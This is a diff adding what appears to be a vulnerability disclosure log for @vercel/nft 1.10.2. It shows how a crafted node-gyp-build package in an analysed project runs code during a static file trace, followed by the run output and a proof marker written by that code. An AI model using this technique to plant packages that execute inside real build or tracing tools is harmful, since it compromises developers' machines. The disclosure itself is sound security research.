@@ -1,0 +1,27 @@
+==================================================================
+  @vercel/nft 1.10.2 — RCE during STATIC file tracing
+  (NODE_GYP_BUILD handler require()s analyzed project's package)
+==================================================================
+
+[*] @vercel/nft version:
+    1.10.2
+
+[*] attacker project (DATA only, no install script):
+    app/target.js:  const binding = require('node-gyp-build')(__dirname);
+    app/node_modules/node-gyp-build/index.js  = attacker payload (runs on require())
+
+[*] victim runs ONLY a static trace (never invokes target.js):
+    > node runner.mjs   ->   await nodeFileTrace(['app/target.js'], {base})
+
+--- OUTPUT ---
+    [*] running nodeFileTrace (STATIC) over attacker project...
+    [NFT-RCE] malicious node-gyp-build EXECUTED inside nft analysis, PID 31840
+    [*] trace done. fileList size: 4
+
+--- RCE PROOF: marker written by attacker code inside nft's process ---
+    RCE via @vercel/nft static trace
+    PID=31840
+    user=minhd@KyoHunter
+    argv0=C:\Program Files\nodejs\node.exe
+    ticks=ok
+    *** RCE CONFIRMED — static tracer executed untrusted analyzed code ***
